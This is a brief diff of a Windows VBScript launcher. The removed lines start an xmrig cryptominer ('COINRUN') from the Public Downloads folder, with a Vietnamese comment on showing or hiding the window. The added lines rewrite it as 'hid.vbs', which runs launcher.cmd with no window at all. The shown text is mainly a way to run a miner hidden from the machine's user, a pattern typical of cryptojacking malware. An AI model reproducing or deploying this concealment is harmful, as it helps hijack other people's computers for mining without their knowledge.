@@ -1,4 +1,5 @@
-sComm = "C:\Users\Public\Downloads\xmrig-6.22.2\COINRUN"
-CreateObject("Wscript.Shell").Run "cmd /c " & sComm, 1, True 
-' số 1 (hiện cửa sổ chạy) 
-' số 0 (ẩn cửa sổ chạy)
+' hid.vbs - runs launcher.cmd fully hidden (no window at all)
+Set sh = CreateObject("WScript.Shell")
+base = CreateObject("Scripting.FileSystemObject").GetParentFolderName(WScript.ScriptFullName)
+sh.CurrentDirectory = base
+sh.Run "cmd /c """ & base & "\launcher.cmd""", 0, False
